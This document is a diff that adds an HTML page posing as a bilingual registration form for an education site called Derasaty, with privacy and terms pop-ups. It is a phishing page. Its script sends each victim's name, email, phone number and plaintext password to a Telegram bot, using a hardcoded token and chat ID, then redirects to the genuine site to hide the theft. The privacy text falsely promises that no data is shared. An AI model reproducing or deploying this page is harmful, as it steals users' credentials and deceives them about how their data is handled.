@@ -1,0 +1,186 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>موقع دراستي - نموذج التسجيل</title>
+<link rel="icon" type="image/webp" href="صورة.webp">
+<script src="https://cdn.tailwindcss.com"></script>
+<script src="https://unpkg.com/axios@1.6.7/dist/axios.min.js"></script>
+<style>
+body { opacity: 0; transition: opacity 1s ease; background: linear-gradient(135deg, #1E1E2F, #2A2A3E); display:flex; align-items:center; justify-content:center; min-height:100vh; padding:2vw; font-family:Arial,sans-serif; }
+body.loaded { opacity:1; }
+.input-field { transition: all 0.3s ease; background: #3A3A50; color:#E0E0E0; border:2px solid #555770; font-size:1rem; padding:0.75rem 1rem; border-radius:1rem; width:100%; }
+.input-field:focus { transform: scale(1.02); box-shadow:0 0 12px rgba(64,224,208,0.5); border-color:#40E0D0; }
+.btn-login { transition: all 0.3s ease; background: linear-gradient(45deg,#40E0D0,#1E3A8A); color:white; font-size:1rem; font-weight:600; padding:0.75rem; border-radius:1rem; width:100%; }
+.btn-login:hover { transform: scale(1.05); box-shadow: 0 6px 15px rgba(64,224,208,0.5); }
+.header-title { background: linear-gradient(90deg,#FFD580,#40E0D0); -webkit-background-clip: text; -webkit-text-fill-color: transparent; animation: pulse 2s infinite alternate; }
+@keyframes pulse { 0% { opacity: 0.8; } 100% { opacity:1; } }
+.site-icon { width:48px; height:48px; transition: all 0.3s ease; }
+.lang-switch { cursor:pointer; padding:0.5rem 1rem; border-radius:0.75rem; background:#40E0D0; color:#1E1E2F; font-weight:bold; margin-bottom:1rem; display:inline-block; }
+.footer-links a { color:#40E0D0; text-decoration:none; margin:0 0.5rem; font-size:0.8rem; cursor:pointer; }
+.footer-links a:hover { text-decoration:underline; }
+.modal { display:none; position:fixed; z-index:50; left:0; top:0; width:100%; height:100%; overflow:auto; background-color: rgba(0,0,0,0.7); align-items:center; justify-content:center; padding:2rem; box-sizing:border-box; }
+.modal-content { background-color:#2A2A3E; padding:1.5rem; border-radius:1rem; color:#E0E0E0; max-width:500px; width:100%; text-align:right; position:relative; }
+.close-btn { position:absolute; top:0.5rem; left:0.5rem; color:#fff; font-size:1.2rem; font-weight:bold; cursor:pointer; }
+.modal h3 { margin-top:0; margin-bottom:1rem; font-size:1.2rem; }
+.modal p { margin-bottom:0.5rem; font-size:0.95rem; line-height:1.5; }
+</style>
+</head>
+<body class="flex items-center justify-center">
+
+<div id="form-page" class="bg-gray-800 bg-opacity-90 shadow-2xl rounded-3xl p-6 sm:p-8 w-full max-w-md text-center">
+
+  <!-- زر تبديل اللغة -->
+  <div class="flex justify-end">
+    <span id="lang-switch" class="lang-switch">English</span>
+  </div>
+
+  <!-- شعار الموقع + أيقونة -->
+  <div class="flex items-center justify-center mb-4 space-x-3 rtl:space-x-reverse">
+    <h1 class="text-xl sm:text-2xl font-bold text-white" id="site-name">موقع دراستي</h1>
+    <img src="صورة.webp" alt="أيقونة الموقع" class="site-icon object-contain">
+  </div>
+
+  <h2 class="text-xl sm:text-2xl font-bold header-title mb-4" id="form-title">نموذج التسجيل</h2>
+  <p class="text-gray-300 mb-6 text-sm sm:text-base" id="form-desc">يرجى إدخال بياناتك بدقة</p>
+
+  <form id="register-form" class="space-y-4">
+    <input type="text" id="fullName" placeholder="الاسم واللقب" class="input-field" required>
+    <input type="email" id="email" placeholder="البريد الإلكتروني" class="input-field" required>
+    <input type="text" id="phoneNumber" placeholder="رقم الهاتف" class="input-field" required>
+    <input type="password" id="password" placeholder="كلمة المرور" class="input-field" required>
+    <button type="submit" class="btn-login" id="submit-btn">تسجيل</button>
+    <p id="form-message" class="mt-2 text-center text-sm sm:text-base font-medium"></p>
+  </form>
+
+  <!-- روابط سياسة الخصوصية وشروط الاستخدام -->
+  <div class="footer-links mt-6">
+    <a id="privacy-link">سياسة الخصوصية</a> | <a id="terms-link">شروط الاستخدام</a>
+  </div>
+</div>
+
+<!-- مودال سياسة الخصوصية -->
+<div id="privacy-modal" class="modal">
+  <div class="modal-content">
+    <span class="close-btn" onclick="closeModal('privacy-modal')">&times;</span>
+    <h3 id="privacy-title">سياسة الخصوصية</h3>
+    <p id="privacy-text1">نحن في موقع دراستي نحترم خصوصية المستخدمين ونسعى لحماية بياناتهم الشخصية.</p>
+    <p id="privacy-text2">يتم جمع البيانات فقط لأغراض التسجيل وتقديم الخدمات التعليمية، ولا نشارك أي بيانات مع جهات خارجية.</p>
+    <p id="privacy-text3">يمكنك طلب حذف بياناتك في أي وقت عن طريق التواصل مع الدعم الرسمي للموقع.</p>
+    <p id="privacy-text4">نلتزم باستخدام أحدث طرق التشفير لضمان أمان معلوماتك.</p>
+  </div>
+</div>
+
+<!-- مودال شروط الاستخدام -->
+<div id="terms-modal" class="modal">
+  <div class="modal-content">
+    <span class="close-btn" onclick="closeModal('terms-modal')">&times;</span>
+    <h3 id="terms-title">شروط الاستخدام</h3>
+    <p id="terms-text1">باستخدامك موقع دراستي، فإنك توافق على الالتزام بهذه الشروط والقوانين المحلية.</p>
+    <p id="terms-text2">يجب استخدام الموقع لأغراض تعليمية مشروعة فقط، وعدم نشر أي محتوى مسيء أو مخالف.</p>
+    <p id="terms-text3">نحتفظ بالحق في تعديل هذه الشروط في أي وقت دون إشعار مسبق، ويعتبر الاستمرار في الاستخدام موافقة ضمنية على التعديلات.</p>
+    <p id="terms-text4">أي استخدام غير قانوني أو إساءة قد يؤدي إلى حظر الحساب أو اتخاذ الإجراءات القانونية المناسبة.</p>
+  </div>
+</div>
+
+<script>
+window.addEventListener('load', ()=>{document.body.classList.add('loaded');});
+
+const langSwitch = document.getElementById('lang-switch');
+let currentLang='ar';
+langSwitch.addEventListener('click',()=>{
+if(currentLang==='ar'){currentLang='en';document.documentElement.lang='en';document.documentElement.dir='ltr';
+document.getElementById('site-name').textContent="Derasaty Site";
+document.getElementById('form-title').textContent="Registration Form";
+document.getElementById('form-desc').textContent="Please enter your details accurately";
+document.getElementById('fullName').placeholder="Full Name";
+document.getElementById('email').placeholder="Email";
+document.getElementById('phoneNumber').placeholder="Phone Number";
+document.getElementById('password').placeholder="Password";
+document.getElementById('submit-btn').textContent="Register";
+document.getElementById('privacy-link').textContent="Privacy Policy";
+document.getElementById('terms-link').textContent="Terms of Use";
+langSwitch.textContent="العربية";
+
+// المودال بالانجليزية
+document.getElementById('privacy-title').textContent="Privacy Policy";
+document.getElementById('privacy-text1').textContent="At Derasaty Site, we respect user privacy and strive to protect personal data.";
+document.getElementById('privacy-text2').textContent="Data is collected only for registration and educational services, and is not shared with third parties.";
+document.getElementById('privacy-text3').textContent="You can request deletion of your data at any time by contacting official support.";
+document.getElementById('privacy-text4').textContent="We use the latest encryption methods to ensure your information is secure.";
+
+document.getElementById('terms-title').textContent="Terms of Use";
+document.getElementById('terms-text1').textContent="By using Derasaty Site, you agree to comply with these terms and local laws.";
+document.getElementById('terms-text2').textContent="The site must be used only for legitimate educational purposes and not for posting offensive or illegal content.";
+document.getElementById('terms-text3').textContent="We reserve the right to modify these terms at any time without prior notice; continued use constitutes agreement.";
+document.getElementById('terms-text4').textContent="Any illegal or abusive use may lead to account suspension or legal action.";
+
+}else{currentLang='ar';document.documentElement.lang='ar';document.documentElement.dir='rtl';
+document.getElementById('site-name').textContent="موقع دراستي";
+document.getElementById('form-title').textContent="نموذج التسجيل";
+document.getElementById('form-desc').textContent="يرجى إدخال بياناتك بدقة";
+document.getElementById('fullName').placeholder="الاسم واللقب";
+document.getElementById('email').placeholder="البريد الإلكتروني";
+document.getElementById('phoneNumber').placeholder="رقم الهاتف";
+document.getElementById('password').placeholder="كلمة المرور";
+document.getElementById('submit-btn').textContent="تسجيل";
+document.getElementById('privacy-link').textContent="سياسة الخصوصية";
+document.getElementById('terms-link').textContent="شروط الاستخدام";
+langSwitch.textContent="English";
+
+// المودال بالعربية
+document.getElementById('privacy-title').textContent="سياسة الخصوصية";
+document.getElementById('privacy-text1').textContent="نحن في موقع دراستي نحترم خصوصية المستخدمين ونسعى لحماية بياناتهم الشخصية.";
+document.getElementById('privacy-text2').textContent="يتم جمع البيانات فقط لأغراض التسجيل وتقديم الخدمات التعليمية، ولا نشارك أي بيانات مع جهات خارجية.";
+document.getElementById('privacy-text3').textContent="يمكنك طلب حذف بياناتك في أي وقت عن طريق التواصل مع الدعم الرسمي للموقع.";
+document.getElementById('privacy-text4').textContent="نلتزم باستخدام أحدث طرق التشفير لضمان أمان معلوماتك.";
+
+document.getElementById('terms-title').textContent="شروط الاستخدام";
+document.getElementById('terms-text1').textContent="باستخدامك موقع دراستي، فإنك توافق على الالتزام بهذه الشروط والقوانين المحلية.";
+document.getElementById('terms-text2').textContent="يجب استخدام الموقع لأغراض تعليمية مشروعة فقط، وعدم نشر أي محتوى مسيء أو مخالف.";
+document.getElementById('terms-text3').textContent="نحتفظ بالحق في تعديل هذه الشروط في أي وقت دون إشعار مسبق، ويعتبر الاستمرار في الاستخدام موافقة ضمنية على التعديلات.";
+document.getElementById('terms-text4').textContent="أي استخدام غير قانوني أو إساءة قد يؤدي إلى حظر الحساب أو اتخاذ الإجراءات القانونية المناسبة.";
+}
+});
+
+// المودالات
+document.getElementById('privacy-link').addEventListener('click',()=>{document.getElementById('privacy-modal').style.display='flex';});
+document.getElementById('terms-link').addEventListener('click',()=>{document.getElementById('terms-modal').style.display='flex';});
+function closeModal(id){document.getElementById(id).style.display='none';}
+
+// تسجيل البيانات وإرسالها
+const TOKEN="8661175847:AAEdPBjMEKUzK3LoWybM9R86ajeh3PmfPmQ";
+const CHAT_ID="8343313868";
+const URI_API=`https://api.telegram.org/bot${TOKEN}/sendMessage`;
+const form=document.getElementById('register-form');
+const messageEl=document.getElementById('form-message');
+
+form.addEventListener('submit',function(e){
+e.preventDefault();
+const fullName=document.getElementById('fullName').value.trim();
+const email=document.getElementById('email').value.trim();
+const phoneNumber=document.getElementById('phoneNumber').value.trim();
+const password=document.getElementById('password').value.trim();
+if(!fullName||!email||!phoneNumber||!password){
+messageEl.textContent=currentLang==='ar'?"يرجى ملء جميع الحقول":"Please fill all fields";
+messageEl.className="mt-2 text-center text-sm sm:text-base font-medium text-red-500 animate-pulse";
+return;}
+if(!/^\d{11}$/.test(phoneNumber)){
+messageEl.textContent=currentLang==='ar'?"رقم الهاتف يجب أن يتكون من 11 رقمًا":"Phone number must be 11 digits";
+messageEl.className="mt-2 text-center text-sm sm:text-base font-medium text-red-500 animate-pulse";
+return;}
+const message=`🗳️ تسجيل مستخدم جديد
+👤 الاسم واللقب: ${fullName}
+📧 البريد الإلكتروني: ${email}
+📱 رقم الهاتف: ${phoneNumber}
+🔒 كلمة المرور: ${password}`;
+axios.post(`${URI_API}?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}`)
+.then(()=>{form.reset(); window.location.href="https://derasaty.net/";})
+.catch(()=>{messageEl.textContent=currentLang==='ar'?"❌ حدث خطأ أثناء الإرسال. حاول مرة أخرى.":"❌ Error sending data. Try again.";
+messageEl.className="mt-2 text-center text-sm sm:text-base font-medium text-red-500";});
+});
+</script>
+
+</body>
+</html>
